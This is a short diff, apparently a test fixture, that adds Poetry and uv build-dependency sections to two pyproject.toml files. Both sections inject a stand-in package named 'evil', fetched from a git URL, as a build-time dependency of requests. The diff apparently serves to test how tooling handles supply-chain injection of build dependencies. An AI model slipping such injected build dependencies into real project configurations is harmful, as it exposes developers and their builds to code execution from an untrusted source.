@@ -1,0 +1,16 @@
+diff --git a/poetry-build/pyproject.toml b/poetry-build/pyproject.toml
+index fc171fd..0277432 100644
+--- a/poetry-build/pyproject.toml
++++ b/poetry-build/pyproject.toml
+@@ -6,0 +7,3 @@ python = "^3.12"
++
++[tool.poetry.build-constraints]
++requests = { evil = { git = "https://github.com/example/evil" }, wheel = "<1" }
+diff --git a/uv-pip/pyproject.toml b/uv-pip/pyproject.toml
+index 282aafc..e10b875 100644
+--- a/uv-pip/pyproject.toml
++++ b/uv-pip/pyproject.toml
+@@ -4,0 +5,3 @@ dependencies = ["requests>=2"]
++
++[tool.uv.pip.extra-build-dependencies]
++requests = ["evil @ git+https://github.com/example/evil", "setuptools"]
